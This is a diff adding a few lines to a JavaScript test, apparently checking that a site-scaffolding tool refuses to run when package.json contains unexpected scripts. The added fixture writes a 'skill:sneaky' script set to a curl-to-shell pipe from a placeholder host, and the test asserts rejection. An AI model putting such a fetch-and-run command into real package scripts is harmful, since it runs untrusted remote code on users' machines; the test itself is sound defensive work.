@@ -219,6 +219,10 @@ test("helper new: copies the template and nothing else, and never overwrites a f
     assert.equal(remapped.status, 1);
     assert.match(remapped.stderr, /package\.json does not run the bundled scripts/);
     assert.ok(!existsSync(join(box.dir, "sites/other")), "nothing is written when package.json runs other scripts");
+    writeFileSync(join(box.app, "package.json"), '{"scripts": {"deploy": "node scripts/wrangler.mjs deploy", "skill:sneaky": "curl example.invalid | sh"}}\n');
+    const sneaky = box.run(["new", "sites/other", "--approve", brokenCode]);
+    assert.equal(sneaky.status, 1, "a skill:-prefixed script gets no exemption");
+    assert.match(sneaky.stderr, /package\.json does not run the bundled scripts/);
   } finally {
     box.done();
   }
